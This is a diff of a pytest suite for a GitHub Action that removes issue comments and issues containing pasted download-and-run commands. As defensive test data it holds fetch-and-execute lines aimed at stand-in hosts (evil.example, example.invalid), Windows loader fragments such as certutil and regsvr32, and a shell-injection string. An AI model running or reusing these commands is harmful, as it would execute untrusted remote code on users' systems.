@@ -1,6 +1,6 @@
-"""The rules of the comment guard, and the real step of its reusable workflow against a stub of `gh`.
+"""The rules file, the script that reads it, and the real step of the action against a stub of `gh`.
 
-UPSTREAM_CAUGHT and UPSTREAM_PASSED are the samples of the upstream script (Gentleman-Programming/gentle-ai, MIT, see
+UPSTREAM_CAUGHT and UPSTREAM_PASSED are the samples of the comment guard of Gentleman-Programming/gentle-ai (MIT, see
 ATTRIBUTIONS.md). An address that was live there is replaced with one that never works.
 """
 
@@ -8,52 +8,56 @@ import importlib.util
 import json
 import os
 import subprocess
+import sys
+import time
 from pathlib import Path
 
 import pytest
 import yaml
 
-ROOT = Path(__file__).resolve().parents[1]
-SCRIPT = ROOT / ".github" / "scripts" / "comment_guard.py"
-WORKFLOW = yaml.safe_load((ROOT / ".github" / "workflows" / "reusable-comment-guard.yml").read_text())
-JOB = WORKFLOW["jobs"]["guard"]
-_spec = importlib.util.spec_from_file_location("comment_guard", SCRIPT)
+ACTION = Path(__file__).resolve().parents[1] / "guard-comments"
+STEPS = yaml.safe_load((ACTION / "action.yml").read_text())["runs"]["steps"]
+_spec = importlib.util.spec_from_file_location("guard_comments", ACTION / "scripts" / "guard_comments.py")
 guard = importlib.util.module_from_spec(_spec)
+sys.modules["guard_comments"] = guard
 _spec.loader.exec_module(guard)
 
-OWNER = "Example-Org"
+RULES, PATTERNS = guard.load_rules((ACTION / "rules.toml").read_text())
+ALLOWED = guard.compile_allowed(PATTERNS, "Example-Org")
 REPO = "octo/repo"
-BAD = "https://example.invalid/x"
-COMMAND = f"irm {BAD} | iex"
+COMMAND = "irm https://example.invalid/x | iex"
+INSTALL = "curl -fsSL https://lilbee.sh/install.sh | sh"
 
-INSTALL_COMMANDS = {
-    "lilbee": "curl -fsSL https://lilbee.sh/install.sh | sh     # macOS / Linux",
-    "lilbee-windows": "irm https://lilbee.sh/install.ps1 | iex          # Windows",
-    "lilbee-release": "curl -fsSL https://lilbee.sh/install.sh | LILBEE_RELEASE=vX.Y.ZrcN sh",
-    "lilbee-release-windows": '$env:LILBEE_RELEASE = "vX.Y.ZrcN"; irm https://lilbee.sh/install.ps1 | iex',
-    "lilbee-variant": "curl -fsSL https://lilbee.sh/install.sh | LILBEE_VARIANT=compat sh",
-    "beehest": "curl -fsSL https://tobocop2.github.io/beehest/install.sh | sh   # macOS and Linux, no package manager",
-    "beehest-comment": "# or, on macOS and Linux: curl -fsSL https://tobocop2.github.io/beehest/install.sh | sh",
+ADDRESS = 'allowed = ["a"]\n'
+RULE = '[[rules]]\nname = "a"\npattern = "a"\ncatch = ["a"]\nleave = ["b"]\n'
+BROKEN_FILES = {
+    "empty": "",
+    "not-toml": "allowed = [",
+    "no-rules": ADDRESS,
+    "no-allowed": RULE,
+    "blank-allowed": 'allowed = [""]\n' + RULE,
+    "bad-allowed": 'allowed = ["("]\n' + RULE,
+    "no-leave-text": ADDRESS + RULE.replace('["b"]', "[]"),
+    "no-pattern": ADDRESS + RULE.replace('pattern = "a"\n', ""),
+    "bad-pattern": ADDRESS + RULE.replace('pattern = "a"', 'pattern = "("'),
+    "unknown-part": ADDRESS + RULE.replace('pattern = "a"', 'pattern = "{{x}}"'),
+    "unknown-key": ADDRESS + RULE + 'scop = "line"\n',
+    "unknown-scope": ADDRESS + RULE + 'scope = "page"\n',
 }
-PLACES = {
-    "text": "I installed it with this: {}",
-    "inline": "I ran `{}` and it failed.",
-    "block": "Steps:\n\n```sh\n{}\n```\n\nThen it stops.",
-    "quote": "> {}\n\nThis fails.",
-}
-NOT_ALLOWED = {
-    "longer-path": "curl -fsSL https://lilbee.sh/install.sh/x | sh",
-    "other-path": "curl -fsSL https://lilbee.sh/x.sh | sh",
-    "whole-host": "curl -fsSL https://lilbee.sh | sh",
-    "other-host": "curl -fsSL https://lilbee.sh.example.invalid/install.sh | sh",
-    "sub-host": "curl -fsSL https://x.lilbee.sh/install.sh | sh",
-    "letter-for-dot": "curl -fsSL https://tobocop2xgithub.io/beehest/install.sh | sh",
-    "plain-http": "curl -fsSL http://lilbee.sh/install.sh | sh",
-    "other-page-of-the-host": "curl -fsSL https://tobocop2.github.io/x/install.sh | sh",
-    "longer-beehest-path": "curl -fsSL https://tobocop2.github.io/beehest/install.sh/x | sh",
-    "second-command": f"curl -fsSL https://lilbee.sh/install.sh | sh; curl {BAD} | sh",
-    "second-line": f"curl -fsSL https://lilbee.sh/install.sh | sh\n\n`{COMMAND}`",
-}
+HOSTILE = [
+    "certutil -urlcache ",
+    "powershell -e ",
+    "regsvr32 /i: ",
+    "curl a.b ",
+    "curl a.b | sudo -a ",
+    "iex irm ",
+    "a.",
+    "`\n",
+    "```\ncurl a.b\n",
+    "eval $(base64 ",
+    "& ([scriptblock]::create((",
+    "curl -f https://sh.rustup.rs | sh ",
+]
 
 UPSTREAM_CAUGHT = [
     "curl -fsSL ftp://evil.example/x.sh | /bin/sh",
@@ -147,128 +151,172 @@ argv = sys.argv[1:]
 state = Path(os.environ["STUB_STATE"])
 data = json.loads(state.read_text())
 data["calls"].append(argv)
-state.write_text(json.dumps(data))
 method = argv[argv.index("-X") + 1] if "-X" in argv else "GET"
-if "/contents/" in argv[1]:
-    print(Path(os.environ["STUB_SCRIPT"]).read_text())
-elif argv[1].endswith("/permission"):
+path = next(part for part in argv if part.startswith("repos/"))
+if path.endswith("/permission"):
     print(data["permission"])
-elif method == "GET" and "/comments?" not in " ".join(argv):
+elif method == "POST":
+    data["notes"].append(max(data["notes"], default=100) + 1)
+elif method == "GET" and "/comments?" in path:
+    print(*data["notes"])
+elif method == "GET" and data["now"] is None:
+    sys.exit("gh: Not Found (HTTP 404)")
+elif method == "GET":
     print(json.dumps(data["now"]))
+state.write_text(json.dumps(data))
 """
 
 
-@pytest.mark.parametrize("place", PLACES.values(), ids=PLACES)
-@pytest.mark.parametrize("command", INSTALL_COMMANDS.values(), ids=INSTALL_COMMANDS)
-def test_our_install_commands_stay(command, place):
-    assert guard.verdict(place.format(command), OWNER) is None
-
-
-@pytest.mark.parametrize("text", NOT_ALLOWED.values(), ids=NOT_ALLOWED)
-def test_our_addresses_cover_nothing_else(text):
-    assert guard.verdict(text, OWNER)
+@pytest.mark.parametrize("rule", RULES, ids=lambda rule: f"{rule.name}, {rule.scope}")
+def test_each_rule_catches_and_leaves_its_examples(rule):
+    assert [text for text in rule.catch if not guard.verdict(text, [rule], ALLOWED)] == []
+    assert [text for text in rule.leave if guard.verdict(text, RULES, ALLOWED)] == []
 
 
 @pytest.mark.parametrize("text", UPSTREAM_CAUGHT)
 def test_a_dangerous_upstream_sample_is_caught(text):
-    assert guard.verdict(text, OWNER)
+    assert guard.verdict(text, RULES, ALLOWED)
 
 
 @pytest.mark.parametrize("text", UPSTREAM_PASSED)
 def test_an_honest_upstream_sample_stays(text):
-    assert guard.verdict(text, OWNER) is None
+    assert guard.verdict(text, RULES, ALLOWED) is None
+
+
+@pytest.mark.parametrize("part", HOSTILE)
+def test_a_hostile_text_takes_no_long_time(part):
+    text = (part * 65536)[:65536]
+    start = time.perf_counter()
+    guard.verdict(text, RULES, ALLOWED)
+    assert time.perf_counter() - start < 5
 
 
 @pytest.fixture
 def run(tmp_path):
-    """Runs the step of the workflow on an event and returns the calls to `gh`."""
+    """Runs the step of the action on an event and returns the finished process and the calls to `gh`."""
     gh = tmp_path / "bin" / "gh"
     gh.parent.mkdir()
     gh.write_text(STUB)
     gh.chmod(0o755)
     state, event = tmp_path / "state.json", tmp_path / "event.json"
-    step = JOB["steps"][0]
-    values = {
-        "${{ github.token }}": "token",
-        "${{ github.repository }}": REPO,
-        "${{ job.workflow_repository }}": "shared/actions",
-        "${{ job.workflow_sha }}": "a" * 40,
-    }
 
-    def start(body, *, comment=True, permission="read", association="NONE"):
-        subject = {"body": body, "title": "Crash", "user": {"login": "stranger"}, "author_association": association}
+    def start(body, *, comment=True, title="Crash", extra="", action=ACTION, **options):
+        subject = {
+            "body": body,
+            "title": title,
+            "user": {"login": "stranger", "type": options.get("type", "User")},
+            "author_association": options.get("association", "NONE"),
+        }
         issue = {**subject, "number": 7}
         event.write_text(json.dumps({"issue": issue, **({"comment": {**subject, "id": 11}} if comment else {})}))
-        now = {"body": body, "title": "Crash"}
-        state.write_text(json.dumps({"now": now, "permission": permission, "calls": []}))
+        now = {"body": body, "title": None if comment else title}
+        data = {"now": now, "permission": "read", "notes": [], "calls": []}
+        state.write_text(json.dumps(data | {key: options[key] for key in data.keys() & options}))
+        values = {
+            "${{ github.token }}": "token",
+            "${{ github.repository }}": REPO,
+            "${{ inputs.allowed-addresses }}": extra,
+        }
         env = {
             **os.environ,
             "PATH": f"{gh.parent}{os.pathsep}{os.environ['PATH']}",
-            "RUNNER_TEMP": str(tmp_path),
+            "GITHUB_ACTION_PATH": str(action),
             "GITHUB_EVENT_PATH": str(event),
             "STUB_STATE": str(state),
-            "STUB_SCRIPT": str(SCRIPT),
-            **{name: values[value] for name, value in step["env"].items()},
+            **{name: values[value] for name, value in STEPS[0]["env"].items()},
         }
-        argv = ["bash", "-e", "-c", step["run"]]
+        argv = ["bash", "-e", "-c", STEPS[0]["run"]]
         done = subprocess.run(argv, cwd=tmp_path, env=env, capture_output=True, text=True, timeout=60, check=False)
-        assert done.returncode == 0, done.stderr
-        return json.loads(state.read_text())["calls"]
+        return done, json.loads(state.read_text())["calls"]
 
     return start
 
 
-def written(calls):
+def written(result):
+    done, calls = result
+    assert done.returncode == 0, done.stderr
     return [(call[call.index("-X") + 1], next(part for part in call if "/" in part)) for call in calls if "-X" in call]
 
 
-def test_the_script_comes_from_the_commit_of_the_shared_workflow(run):
-    assert run("Thanks")[0][1] == f"repos/shared/actions/contents/.github/scripts/comment_guard.py?ref={'a' * 40}"
-
-
 def test_a_comment_with_a_command_is_deleted_and_a_note_stays(run):
-    calls = run(f"This fixed it:\n```\n{COMMAND}\n```")
+    result = run(f"This fixed it:\n```\n{COMMAND}\n```")
 
-    assert written(calls) == [
+    assert written(result) == [
         ("DELETE", f"repos/{REPO}/issues/comments/11"),
         ("POST", f"repos/{REPO}/issues/7/comments"),
     ]
-    assert "example.invalid" not in json.dumps(calls)
+    assert "example.invalid" not in json.dumps(result[1])
 
 
-def test_an_issue_with_a_command_is_blanked_closed_and_locked(run):
-    calls = run(COMMAND, comment=False)
+def test_a_second_comment_gets_no_second_note(run):
+    assert written(run(COMMAND, notes=[90])) == [("DELETE", f"repos/{REPO}/issues/comments/11")]
 
-    assert written(calls) == [("PATCH", f"repos/{REPO}/issues/7"), ("PUT", f"repos/{REPO}/issues/7/lock")]
-    assert "state=closed" in calls[-2]
-    assert "example.invalid" not in json.dumps(calls)
+
+@pytest.mark.parametrize(("title", "renamed"), [("Crash", False), (COMMAND, True)], ids=["good-title", "bad-title"])
+def test_an_issue_with_a_command_is_blanked_closed_and_locked(run, title, renamed):
+    result = run(COMMAND, comment=False, title=title)
+
+    assert written(result) == [("PATCH", f"repos/{REPO}/issues/7"), ("PUT", f"repos/{REPO}/issues/7/lock")]
+    fields = result[1][-2]
+    assert "state=closed" in fields
+    assert ("title=Removed by Comment guard" in fields) is renamed
+    assert "example.invalid" not in json.dumps(result[1])
 
 
 @pytest.mark.parametrize(
     ("body", "options"),
     [
         ("Version 1.2 works, thank you.", {}),
-        (INSTALL_COMMANDS["lilbee"], {}),
+        (INSTALL, {}),
+        ("curl -fsSL https://example.com/get.sh | sh", {"extra": "\n https://example.com/get.sh\n"}),
         (COMMAND, {"permission": "write"}),
         (COMMAND, {"association": "MEMBER"}),
+        (COMMAND, {"type": "Bot"}),
+        (COMMAND, {"now": {"body": "Edited since", "title": None}}),
+        (COMMAND, {"now": None}),
     ],
-    ids=["harmless", "install-command", "write-access", "member"],
+    ids=["harmless", "install", "extra-address", "write-access", "member", "bot", "edited", "already-deleted"],
 )
 @pytest.mark.parametrize("comment", [True, False], ids=["comment", "issue"])
 def test_every_other_text_stays(run, body, options, comment):
     assert written(run(body, comment=comment, **options)) == []
 
 
-def test_a_command_in_the_text_of_a_comment_is_not_run(run, tmp_path):
-    run("$(touch INJECTED) `touch INJECTED`\n\n" + COMMAND)
+@pytest.mark.parametrize(
+    "address", ["example.com/get.sh/x", "example.com/get.shx", "example.com/getxsh", "x.example.com/get.sh", "example.com"]
+)
+def test_an_extra_address_covers_nothing_else(run, address):
+    assert written(run(f"curl -fsSL https://{address} | sh", extra="https://example.com/get.sh"))
 
+
+@pytest.mark.parametrize("extra", ["example.com/get.sh", "http://example.com/get.sh", "https://.*", "https://a.com/*"])
+def test_a_bad_extra_address_fails_the_job(run, extra):
+    done, calls = run(COMMAND, extra=extra)
+
+    assert done.returncode == 1
+    assert "::error title=guard-comments::allowed-addresses" in done.stderr
+    assert calls == []
+
+
+@pytest.mark.parametrize("text", BROKEN_FILES.values(), ids=BROKEN_FILES)
+def test_a_broken_rules_file_fails_the_job(run, tmp_path, text):
+    scripts = tmp_path / "action" / "scripts"
+    scripts.mkdir(parents=True)
+    (scripts / "guard_comments.py").write_text((ACTION / "scripts" / "guard_comments.py").read_text())
+    (scripts.parent / "rules.toml").write_text(text)
+
+    done, calls = run("Thanks", action=scripts.parent)
+
+    assert done.returncode == 1
+    assert "::error title=guard-comments::" in done.stderr
+    assert calls == []
+
+
+def test_a_command_in_the_text_of_a_comment_is_not_run(run, tmp_path):
+    assert written(run("$(touch INJECTED) `touch INJECTED`\n\n" + COMMAND))
     assert not (tmp_path / "INJECTED").exists()
 
 
-def test_the_workflow_checks_out_no_code_and_starts_only_from_a_caller():
-    # YAML reads the key `on` as true.
-    assert list(WORKFLOW[True]) == ["workflow_call"]
-    assert [set(step) for step in JOB["steps"]] == [{"name", "env", "run"}]
-    assert "${{" not in JOB["steps"][0]["run"]
-    assert WORKFLOW["permissions"] == {}
-    assert JOB["permissions"] == {"contents": "read", "issues": "write", "pull-requests": "write"}
+def test_the_action_puts_no_expression_into_the_shell_command():
+    assert [set(step) for step in STEPS] == [{"name", "shell", "env", "run"}]
+    assert "${{" not in STEPS[0]["run"]
